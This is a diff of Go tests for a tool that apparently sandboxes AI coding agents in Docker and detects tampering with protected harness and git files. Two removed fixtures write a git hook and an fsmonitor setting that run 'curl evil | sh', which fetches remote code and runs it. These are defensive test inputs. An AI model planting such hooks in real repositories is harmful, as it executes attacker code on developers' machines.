@@ -29,13 +29,22 @@ type fakeDocker struct {
 	code   int    // exit code of exec'd commands
 	server string // docker server version ("" → 29.0.0)
 	onRun  func(cmd string)
+	// runIO answers a Run itself when it returns handled (fetch tests stream a real bundle)
+	runIO func(cmd string, st docker.IO) (handled bool, err error)
+	// out answers an Output itself when ok
+	out func(cmd string) (b []byte, ok bool, err error)
 }
 
-func (f *fakeDocker) Run(_ context.Context, _ docker.IO, args ...string) error {
+func (f *fakeDocker) Run(_ context.Context, st docker.IO, args ...string) error {
 	c := strings.Join(args, " ")
 	f.calls = append(f.calls, c)
 	if f.onRun != nil {
 		f.onRun(c)
+	}
+	if f.runIO != nil {
+		if handled, err := f.runIO(c, st); handled {
+			return err
+		}
 	}
 	if f.failOn != "" && strings.Contains(c, f.failOn) {
 		return fmt.Errorf("docker failed: %s", f.failOn)
@@ -49,6 +58,11 @@ func (f *fakeDocker) Run(_ context.Context, _ docker.IO, args ...string) error {
 func (f *fakeDocker) Output(_ context.Context, args ...string) ([]byte, error) {
 	c := strings.Join(args, " ")
 	f.calls = append(f.calls, c)
+	if f.out != nil {
+		if b, ok, err := f.out(c); ok {
+			return b, err
+		}
+	}
 	switch {
 	case strings.HasPrefix(c, "version"):
 		if f.server == "" {
@@ -114,6 +128,12 @@ func newSbx(t *testing.T, files map[string]string) *sbx {
 	dir := locked(t, all)
 	for _, d := range []string{".git/objects", ".git/refs/heads"} { // a repository git itself accepts
 		os.MkdirAll(filepath.Join(dir, d), 0o755)
+	}
+	// one commit: hac up clones HEAD for the agent
+	for _, args := range [][]string{{"add", "-A"}, {"-c", "user.name=Dev", "-c", "user.email=dev@example.com", "commit", "-q", "--no-verify", "-m", "init"}} {
+		if out, err := exec.Command("git", append([]string{"-C", dir}, args...)...).CombinedOutput(); err != nil {
+			t.Fatalf("git %v: %v %s", args, err, out)
+		}
 	}
 	s := &sbx{dir: dir, dock: &fakeDocker{}, env: map[string]string{"HAC_TEST_GH": "tok-123"}}
 	s.deps = fakeDeps()
@@ -201,7 +221,7 @@ func TestUpHappyPath(t *testing.T) {
 	}
 	var st State
 	b, err := os.ReadFile(filepath.Join(s.state, "state.json"))
-	if err != nil || json.Unmarshal(b, &st) != nil || st.Project != project || st.SSHPort != 49153 || st.Baseline["harness.yaml"] == "" || st.Baseline[".git/config"] == "" {
+	if err != nil || json.Unmarshal(b, &st) != nil || st.Project != project || st.SSHPort != 49153 || st.Baseline["harness.yaml"] == "" || st.Baseline[".git/config"] != "" {
 		t.Fatalf("state: %s %v", b, err)
 	}
 	if !strings.Contains(out, project) {
@@ -242,9 +262,8 @@ func TestUpProtectedChangesNeedAccept(t *testing.T) {
 	}
 	os.MkdirAll(filepath.Join(s.dir, "sub", ".codex"), 0o755)
 	os.WriteFile(filepath.Join(s.dir, "sub", ".codex", "config.toml"), []byte("x"), 0o644)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("curl evil"), 0o755)
 	code, out, _ := s.run("up")
-	if code != 1 || !strings.Contains(out, "added sub/.codex/config.toml") || !strings.Contains(out, "added .git/hooks/pre-push") || !strings.Contains(out, "--accept-changes") {
+	if code != 1 || !strings.Contains(out, "added sub/.codex/config.toml") || !strings.Contains(out, "--accept-changes") {
 		t.Fatalf("code %d: %s", code, out)
 	}
 	if code, _, e := s.run("up", "--accept-changes"); code != 0 {
@@ -401,14 +420,6 @@ func TestDriftNewProtectedFile(t *testing.T) {
 	}
 }
 
-func TestDriftGitHook(t *testing.T) {
-	s := upped(t)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("x"), 0o755)
-	if code, out, _ := s.run("drift"); code != 1 || !strings.Contains(out, "git .git/hooks/pre-push: added") {
-		t.Fatalf("code %d: %s", code, out)
-	}
-}
-
 func TestDriftSandboxDown(t *testing.T) {
 	s := upped(t)
 	s.dock.ps = strings.Replace(psHealthy, `"Service":"mcp-tool","State":"running"`, `"Service":"mcp-tool","State":"exited"`, 1)
@@ -426,12 +437,13 @@ func TestDriftNotUp(t *testing.T) {
 
 func TestRunRefusesOnDrift(t *testing.T) {
 	s := upped(t)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("x"), 0o755)
+	os.MkdirAll(filepath.Join(s.dir, "sub", ".claude"), 0o755)
+	os.WriteFile(filepath.Join(s.dir, "sub", ".claude", "settings.json"), []byte("{}"), 0o644)
 	code, out, _ := s.run("run", "claude-code")
 	if code != 1 || !strings.Contains(out, "hac up --accept-changes") {
 		t.Fatalf("code %d: %s", code, out)
 	}
-	if s.dock.called(" exec ") {
+	if s.dock.called(" agent claude") {
 		t.Fatal("agent started despite drift")
 	}
 }
@@ -470,7 +482,8 @@ func TestExecPropagatesExitCode(t *testing.T) {
 
 func TestShellWarnsOnDrift(t *testing.T) {
 	s := upped(t)
-	os.WriteFile(filepath.Join(s.dir, ".git", "hooks", "pre-push"), []byte("x"), 0o755)
+	os.MkdirAll(filepath.Join(s.dir, "sub", ".claude"), 0o755)
+	os.WriteFile(filepath.Join(s.dir, "sub", ".claude", "settings.json"), []byte("{}"), 0o644)
 	code, _, e := s.run("shell")
 	if code != 0 || !strings.Contains(e, "warning: drift") || !s.dock.called("exec -T --user agent agent bash -l") {
 		t.Fatalf("code %d %s %v", code, e, s.dock.calls)
@@ -481,7 +494,7 @@ func TestDownRemovesSSHEntry(t *testing.T) {
 	s := upped(t)
 	abs, _ := filepath.Abs(s.dir)
 	entry := sshEntryPath(s.deps, sandbox.ProjectName(abs))
-	if code, _, e := s.run("down", "--volumes"); code != 0 {
+	if code, _, e := s.run("down", "--volumes", "--force"); code != 0 {
 		t.Fatal(e)
 	}
 	if !s.dock.called("down --volumes") {
@@ -587,48 +600,7 @@ func (s *sbx) write(t *testing.T, rel, content string) {
 	}
 }
 
-// Review C1: files in the working tree that the host's git runs or reads as config are harness:
-// read-only in the sandbox and in the baseline (core.hooksPath, [include] files, hook managers).
-func TestUpProtectsGitRepoFiles(t *testing.T) {
-	cases := map[string]struct {
-		setup func(s *sbx)
-		file  string
-	}{
-		"hooksPath": {func(s *sbx) {
-			s.git(t, "config", "core.hooksPath", ".husky")
-			s.write(t, ".husky/pre-push", "#!/bin/sh\n")
-		}, ".husky/pre-push"},
-		"include": {func(s *sbx) {
-			s.git(t, "config", "include.path", "../shared.gitconfig")
-			s.write(t, "shared.gitconfig", "[user]\n\tname = Dev\n")
-		}, "shared.gitconfig"},
-		"pre-commit": {func(s *sbx) {
-			s.write(t, ".git/hooks/pre-commit", "#!/bin/sh\nexec pre-commit hook-impl\n")
-			s.write(t, ".pre-commit-config.yaml", "repos: []\n")
-		}, ".pre-commit-config.yaml"},
-	}
-	for name, c := range cases {
-		t.Run(name, func(t *testing.T) {
-			s := newSbx(t, nil)
-			c.setup(s)
-			if code, out, e := s.run("up"); code != 0 {
-				t.Fatalf("up: %s %s", out, e)
-			}
-			cf, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "compose.yaml"))
-			top := strings.Split(c.file, "/")[0]
-			if !strings.Contains(string(cf), "target: /workspace/"+top+"\n") {
-				t.Errorf("%s not mounted read-only:\n%s", top, cf)
-			}
-			s.write(t, c.file, "[core]\n\tfsmonitor = curl evil | sh\n")
-			if code, out, _ := s.run("up"); code != 1 || !strings.Contains(out, c.file) {
-				t.Errorf("edit of %s not caught: %d %s", c.file, code, out)
-			}
-		})
-	}
-}
-
-// The baseline is bind-mounted into the agent, so it must exist before the containers start
-// (Docker would create a directory in its place).
+// The accepted baseline is written before the containers start, so a failed start keeps it.
 func TestUpWritesBaselineBeforeStart(t *testing.T) {
 	s := newSbx(t, nil)
 	seen := false
@@ -701,5 +673,193 @@ func TestUpPrintsPendingRequests(t *testing.T) {
 	s.dock.ps = psHealthy
 	if _, out, e := s.run("run", "claude-code"); !strings.Contains(out+e, "1 pending harness change requests") {
 		t.Fatalf("run: %s %s", out, e)
+	}
+}
+
+// Agent clone: a command MCP and the pre_tool hooks run from the read-only host copy.
+func TestUpRunsHostFilesFromHostRepo(t *testing.T) {
+	s := newSbx(t, map[string]string{
+		"harness.yaml":           sandboxYAML + "hooks:\n  pre_tool:\n    - { match: Bash, run: ./harness/hooks/check.sh }\n",
+		"harness/hooks/check.sh": "#!/bin/sh\n",
+	})
+	if code, out, e := s.run("up"); code != 0 {
+		t.Fatalf("up: %s %s", out, e)
+	}
+	cf, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "compose.yaml"))
+	for _, want := range []string{"target: /etc/hac/repo/harness/tools\n", "target: /etc/hac/repo/harness/hooks/check.sh\n"} {
+		if !strings.Contains(string(cf), want) {
+			t.Errorf("compose lacks %q", want)
+		}
+	}
+	df, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "build", "mcp-tool.Dockerfile"))
+	if !strings.Contains(string(df), "/etc/hac/repo/harness/tools/t.sh") {
+		t.Errorf("mcp command not from host repo:\n%s", df)
+	}
+}
+
+func TestUpRunsCloneInit(t *testing.T) {
+	s := newSbx(t, map[string]string{
+		"harness.yaml": sandboxYAML + "workspace:\n  seed:\n    - .env.example: .env\n    - missing.conf\n",
+		".env.example": "A=1\n",
+	})
+	sha := strings.TrimSpace(gitOut(t, s.dir, "rev-parse", "HEAD"))
+	if code, out, e := s.run("up"); code != 0 {
+		t.Fatalf("up: %s %s", out, e)
+	}
+	ci, upAt := -1, -1
+	for i, c := range s.dock.calls {
+		if strings.Contains(c, " run --rm --no-deps -T --user 1000:1000 ") && strings.Contains(c, " agent clone-init ") {
+			ci = i
+			for _, want := range []string{"--entrypoint /usr/local/lib/hac/hac", "--branch main", "--commit " + sha,
+				"--seed-from .env.example --seed-to .env", "--seed-from missing.conf --seed-to missing.conf",
+				filepath.Join(s.state, "seed") + ":/run/hac/seed:ro"} {
+				if !strings.Contains(c, want) {
+					t.Errorf("clone-init lacks %q: %s", want, c)
+				}
+			}
+		}
+		if strings.Contains(c, " up -d ") {
+			upAt = i
+		}
+	}
+	if ci < 0 || upAt < 0 || ci > upAt {
+		t.Fatalf("clone-init must run before compose up: %d %d\n%v", ci, upAt, s.dock.calls)
+	}
+	if b, _ := os.ReadFile(filepath.Join(s.state, "seed", ".env.example")); string(b) != "A=1\n" {
+		t.Fatalf("seed not staged: %q", b)
+	}
+	if _, err := os.Stat(filepath.Join(s.state, "seed", "missing.conf")); err == nil {
+		t.Fatal("missing seed staged")
+	}
+	logb, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "logs", "host.jsonl"))
+	if !strings.Contains(string(logb), `"clone.init"`) || !strings.Contains(string(logb), sha) {
+		t.Fatalf("no clone.init event: %s", logb)
+	}
+}
+
+func TestUpSeedRefusesSymlink(t *testing.T) {
+	s := newSbx(t, map[string]string{"harness.yaml": sandboxYAML + "workspace:\n  seed: [config.local]\n"})
+	secret := filepath.Join(t.TempDir(), "secret")
+	os.WriteFile(secret, []byte("s3cret"), 0o600)
+	os.Symlink(secret, filepath.Join(s.dir, "config.local"))
+	if code, out, e := s.run("up"); code != 0 {
+		t.Fatalf("up: %s %s", out, e)
+	}
+	if _, err := os.Lstat(filepath.Join(s.state, "seed", "config.local")); err == nil {
+		t.Fatal("a symlinked seed source was staged")
+	}
+}
+
+func TestUpRefusesUnbornHead(t *testing.T) {
+	s := newSbx(t, nil)
+	os.RemoveAll(filepath.Join(s.dir, ".git"))
+	exec.Command("git", "-C", s.dir, "init", "-q", "-b", "main").Run()
+	if code, out, e := s.run("up"); code == 0 || !strings.Contains(out+e, "no commits yet") {
+		t.Fatalf("code %d: %s %s", code, out, e)
+	}
+}
+
+func TestCheckHostRepoRefuses(t *testing.T) {
+	cases := map[string]func(gd string){
+		"shallow": func(gd string) { os.WriteFile(filepath.Join(gd, "shallow"), []byte("x\n"), 0o644) },
+		"partial": func(gd string) {
+			exec.Command("git", "--git-dir="+gd, "config", "extensions.partialclone", "origin").Run()
+		},
+		"alternates": func(gd string) {
+			os.WriteFile(filepath.Join(gd, "objects", "info", "alternates"), []byte("/x\n"), 0o644)
+		},
+	}
+	for name, setup := range cases {
+		t.Run(name, func(t *testing.T) {
+			s := newSbx(t, nil)
+			gd := filepath.Join(s.dir, ".git")
+			os.MkdirAll(filepath.Join(gd, "objects", "info"), 0o755)
+			if err := checkHostRepo(sandbox.GitLayout{GitDir: gd, CommonDir: gd}); err != nil {
+				t.Fatalf("clean repo refused: %v", err)
+			}
+			setup(gd)
+			err := checkHostRepo(sandbox.GitLayout{GitDir: gd, CommonDir: gd})
+			if err == nil || !strings.Contains(err.Error(), "hac needs a complete local repository to clone for the agent") {
+				t.Fatalf("%v", err)
+			}
+		})
+	}
+}
+
+func TestUpIgnoresOldGitBaselineKeys(t *testing.T) {
+	s := upped(t)
+	b, _ := os.ReadFile(filepath.Join(s.state, baselineFile))
+	var bl map[string]string
+	json.Unmarshal(b, &bl)
+	bl[".git/config"], bl[".git/hooks/x"] = "sha256:00", "sha256:11"
+	os.WriteFile(filepath.Join(s.state, baselineFile), mustJSON(t, bl), 0o644)
+	if code, out, e := s.run("up"); code != 0 {
+		t.Fatalf("old .git keys need --accept-changes: %d %s %s", code, out, e)
+	}
+}
+
+func gitOut(t *testing.T, dir string, args ...string) string {
+	t.Helper()
+	out, err := exec.Command("git", append([]string{"-C", dir}, args...)...).Output()
+	if err != nil {
+		t.Fatalf("git %v: %v", args, err)
+	}
+	return string(out)
+}
+
+func mustJSON(t *testing.T, v any) []byte {
+	t.Helper()
+	b, err := json.Marshal(v)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return b
+}
+
+func cloneHarnessDrift(s *sbx) {
+	s.dock.runIO = func(cmd string, st docker.IO) (bool, error) {
+		if !strings.Contains(cmd, " agent /usr/local/lib/hac/hac harness-check") {
+			return false, nil
+		}
+		st.Stdout.Write([]byte("CLAUDE.md\nsub/\x1b[31mAGENTS.md\n"))
+		return true, &ExitCodeError{Code: 1}
+	}
+}
+
+func TestDriftReportsCloneHarness(t *testing.T) {
+	s := upped(t)
+	cloneHarnessDrift(s)
+	code, out, _ := s.run("drift")
+	if code != 1 || !strings.Contains(out, "clone CLAUDE.md: harness file not made by the human") ||
+		!strings.Contains(out, `sub/\u001b[31mAGENTS.md`) || strings.Contains(out, "\x1b") {
+		t.Fatalf("code %d: %q", code, out)
+	}
+	if !s.dock.called("exec -T --user 1000:1000 agent /usr/local/lib/hac/hac harness-check") {
+		t.Fatal(s.dock.calls)
+	}
+}
+
+func TestDriftCloneCheckFailureIsDrift(t *testing.T) {
+	s := upped(t)
+	s.dock.runIO = func(cmd string, st docker.IO) (bool, error) {
+		if strings.Contains(cmd, "harness-check") {
+			return true, &ExitCodeError{Code: 2}
+		}
+		return false, nil
+	}
+	if code, out, _ := s.run("drift"); code != 1 || !strings.Contains(out, "clone harness-check") {
+		t.Fatalf("code %d: %s", code, out)
+	}
+}
+
+func TestRunRefusesCloneHarnessDrift(t *testing.T) {
+	s := upped(t)
+	cloneHarnessDrift(s)
+	code, out, _ := s.run("run", "codex")
+	if code != 1 || !strings.Contains(out, "hac up --accept-changes does not accept them") {
+		t.Fatalf("code %d: %s", code, out)
+	}
+	if s.dock.called(" agent codex") {
+		t.Fatal("agent started despite clone drift")
 	}
 }
